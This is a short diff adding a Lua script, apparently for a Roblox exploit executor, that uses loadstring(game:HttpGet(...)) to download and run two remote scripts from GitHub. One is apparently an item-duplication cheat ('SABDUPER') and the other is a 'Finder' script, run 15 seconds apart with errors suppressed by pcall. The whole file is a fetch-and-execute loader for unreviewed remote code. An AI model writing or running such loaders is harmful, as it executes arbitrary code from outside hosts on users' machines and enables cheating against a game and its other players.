@@ -1,0 +1,9 @@
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/PvBDupeV6/SabDuperV1/refs/heads/main/SABDUPER"))()
+end)
+
+task.wait(15)
+
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Khangdz28/Finder/refs/heads/main/Khng"))()
+end)
